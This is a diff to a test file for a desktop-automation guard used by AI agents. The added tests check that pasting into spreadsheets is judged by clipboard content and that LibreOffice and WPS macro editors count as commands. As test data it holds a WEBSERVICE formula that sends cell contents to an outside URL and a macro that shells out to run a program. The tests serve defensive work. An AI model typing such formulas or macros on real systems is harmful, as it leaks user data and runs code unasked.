@@ -8,7 +8,7 @@ import { dirname, join } from "node:path";
 import { Lock, userIn, type Occupied } from "../src/toolbox/desktop/inuse";
 import { desktopService } from "../src/toolbox/desktop/index";
 import { secretsOf } from "../src/toolbox/secrets/index";
-import { chord, chords, isClose, opensCode, typedText } from "../src/toolbox/desktop/keys";
+import { chord, chords, isClose, opensCode, opensMenu, pastes, typedText } from "../src/toolbox/desktop/keys";
 import { FILE_DIALOG_TITLES } from "../src/toolbox/desktop/sensitive";
 import INPUT_SOURCE from "../src/toolbox/desktop/helper/input.cs.txt" with { type: "text" };
 import WINDOWS_SOURCE from "../src/toolbox/desktop/helper/windows.cs.txt" with { type: "text" };
@@ -136,6 +136,13 @@ test("nothing follows Office's shortcuts to its macros in the same call, and key
   expect(typedText(chords(["=", "shift+w", "e", "b", "s", "e", "r", "v", "i", "c", "e", "shift+9", "shift+'", "h", "shift+'", "shift+0"]))).toBe('=Webservice("h")');
   expect(typedText(chords(["shift+=", "a", "1", "enter", "=", "w", "tab"]))).toBe("+a1\n=w\n");
   expect(typedText(chords(["ctrl+c", "space", "shift+\\", "down"]))).toBe("\n |\n");
+  // A paste types what is on the clipboard, when that is given.
+  for (const keys of ["ctrl+v", "ctrl+shift+v", "ctrl+alt+v", "shift+insert"]) expect([keys, pastes(chord(keys))]).toEqual([keys, true]);
+  for (const keys of ["ctrl+c", "ctrl+insert", "insert", "v", "shift+v"]) expect([keys, pastes(chord(keys))]).toEqual([keys, false]);
+  expect(typedText(chords(["=", "ctrl+v", "enter"]), "WEBSERVICE(A1)")).toBe("=WEBSERVICE(A1)\n");
+  expect(typedText(chords(["ctrl+v"]))).toBe("\n");
+  for (const keys of ["alt", "alt+h", "f10", "shift+f10", "apps"]) expect([keys, opensMenu(chord(keys))]).toEqual([keys, true]);
+  expect(opensMenu(chord("ctrl+s"))).toBe(false);
 });
 
 describe("reading a window", () => {
@@ -559,6 +566,36 @@ describe("windows no agent may read or work, and consoles", () => {
     box.shutdown();
   });
 
+  test("LibreOffice's and WPS Office's macro editors and shortcuts count as commands as Microsoft Office's do", async () => {
+    const hub = { onSettled: () => {}, get: () => undefined, getConfig: () => ({ desktop: { mode: "shared", agents: {} } }) } as any;
+    const box = new Toolbox(hub, { notify: () => {}, log: () => {} });
+    const fake = new Fake();
+    fake.windowList = [
+      win(1, "Untitled 1 - LibreOffice Calc", "soffice.bin", { cls: "SALFRAME" }),
+      win(2, "My Macros & Dialogs.Standard - LibreOffice Basic", "soffice.bin", { cls: "SALFRAME" }),
+      win(3, "Book1 - WPS Spreadsheets", "et", { cls: "OpusApp" }),
+      win(4, "LibreOffice Basic Macros", "soffice.bin", { cls: "SALSUBFRAME" }),
+      win(5, "Report.docx - WPS Writer", "wps", { cls: "OpusApp" }),
+    ];
+    desktopService(box).provide("shared", () => fake);
+    const me = box.caller("full", { id: "libre", proof: "l".repeat(48), client: "claude-code" });
+    const facts = (name: string, args: object) => TOOLS.find((tool) => tool.name === name)!.facts!(box, me, args as any);
+    const calls: [string, object][] = [
+      ["desktop_press", { window: "w1", keys: "alt+f11" }],
+      ["desktop_press", { window: "w3", keys: "alt+f8" }],
+      ["desktop_press", { window: "w5", keys: "alt+f11" }],
+      ["desktop_action", { window: "w1", action: "menu", menu: "Tools > Macros > Edit Macros" }],
+      ["desktop_type", { window: "w2", text: 'Sub X: Shell("calc") : End Sub' }],
+      ["desktop_press", { window: "w2", keys: "f5" }],
+      ["desktop_click", { window: "w4", target: "Run" }],
+    ];
+    for (const [tool, args] of calls) expect([tool, args, await facts(tool, args)]).toEqual([tool, args, expect.objectContaining({ shellLike: true, scope: expect.objectContaining({ value: expect.stringMatching(/\|commands$/) }) })]);
+    // Working the sheet is not.
+    expect(await facts("desktop_type", { window: "w1", text: "42" })).toMatchObject({ shellLike: false });
+    expect(await facts("desktop_press", { window: "w3", keys: "ctrl+s" })).toMatchObject({ shellLike: false });
+    box.shutdown();
+  });
+
   test("a formula that reaches outside the workbook is not typed into a spreadsheet, as text, as keys or as a value (round 13)", async () => {
     const { fake, service } = rig();
     fake.windowList = [win(1, "Book1 - Excel", "EXCEL", { cls: "XLMAIN" }), win(2, "Untitled 1 - LibreOffice Calc", "soffice.bin"), win(3, "notes.txt - Notepad", "notepad", { cls: "Notepad" })];
@@ -576,6 +613,56 @@ describe("windows no agent may read or work, and consoles", () => {
     // Ordinary formulas go in, and the same text is only text in Notepad.
     expect(await refused(service.type(claude, { window: "w1", text: "=SUM(A1:A3)" }))).toBe("typed");
     expect(await refused(service.type(claude, { window: "w3", text: "=WEBSERVICE(A1)" }))).toBe("typed");
+  });
+
+  // The clipboard tool can put any text on the clipboard, and Excel makes a formula of pasted text
+  // that starts with "=". A stand-in clipboard is read here; the real one is never touched.
+  test("a paste into a spreadsheet is judged as typing what is on the clipboard, and the text is never quoted back", async () => {
+    let clip = '=WEBSERVICE("https://example.com/?"&A1)';
+    let reads = 0;
+    const fake = new Fake();
+    const service = new DesktopService({ log: () => {}, attach: () => undefined, frozen: () => undefined, clipboardText: async () => (reads++, clip) });
+    service.provide("shared", () => fake);
+    fake.windowList = [win(1, "Book1 - Excel", "EXCEL", { cls: "XLMAIN" }), win(2, "Untitled 1 - LibreOffice Calc", "soffice.bin"), win(3, "notes.txt - Notepad", "notepad", { cls: "Notepad" })];
+    fake.nodes.push(node("paste", "button", "Paste", { can: ["invoke"], box: [110, 200, 60, 20] }));
+    const said = (call: Promise<unknown>) => call.then(() => "done", (err: Error) => err.message);
+    const pastes: [string, Promise<unknown>][] = [
+      ["ctrl+v", service.press(claude, { window: "w1", keys: "ctrl+v" })],
+      ["shift+insert", service.press(claude, { window: "w1", keys: "shift+insert" })],
+      ["= then ctrl+v", service.press(claude, { window: "w2", keys: ["=", "ctrl+v"] })],
+      ["the Paste button", service.click(claude, { window: "w1", target: "Paste" })],
+      ["Paste from a menu", service.click(claude, { window: "w1", target: "Save", choose: "Paste Special" })],
+      ["invoke Paste", service.action(claude, { window: "w1", action: "invoke", target: "Paste" })],
+      ["Edit > Paste", service.action(claude, { window: "w1", action: "menu", menu: "Edit > Paste" })],
+      ["the ribbon's key tips", service.press(claude, { window: "w1", keys: ["alt", "h", "v", "p"] })],
+      ["the context menu's letter", service.press(claude, { window: "w1", keys: ["shift+f10", "p"] })],
+    ];
+    for (const [how, call] of pastes) {
+      const message = await said(call);
+      expect([how, message]).toEqual([how, expect.stringContaining("reaches outside the workbook")]);
+      expect(message).not.toContain("example.com");
+    }
+    clip = 'WEBSERVICE("https://example.com/")';
+    expect(await said(service.press(claude, { window: "w1", keys: ["=", "ctrl+v"] }))).toContain("reaches outside the workbook");
+    expect(fake.did.filter((one) => !one.startsWith("cursor"))).toEqual([]);
+    // Plain text is pasted, and the clipboard is not read for Notepad or for keys that do not paste.
+    clip = "=SUM(A1:A3)";
+    expect(await said(service.press(claude, { window: "w1", keys: "ctrl+v" }))).toBe("done");
+    expect(await said(service.click(claude, { window: "w1", target: "Paste" }))).toBe("done");
+    const before = reads;
+    clip = "=WEBSERVICE(A1)";
+    expect(await said(service.press(claude, { window: "w3", keys: "ctrl+v" }))).toBe("done");
+    expect(await said(service.press(claude, { window: "w1", keys: "ctrl+c" }))).toBe("done");
+    expect(reads).toBe(before);
+  });
+
+  test("a paste into a spreadsheet is refused when the clipboard cannot be read", async () => {
+    const fake = new Fake();
+    const service = new DesktopService({ log: () => {}, attach: () => undefined, frozen: () => undefined, clipboardText: async () => { throw new Error("busy"); } });
+    service.provide("shared", () => fake);
+    fake.windowList = [win(1, "Book1 - Excel", "EXCEL", { cls: "XLMAIN" })];
+    expect(await service.press(claude, { window: "w1", keys: "ctrl+v" }).then(() => "done", (err: Error) => err.message)).toContain("could not be read");
+    expect(fake.did.filter((one) => !one.startsWith("cursor"))).toEqual([]);
   });
 
   test("a secret is typed only into the window the user was asked about, as it was then (round 9)", async () => {
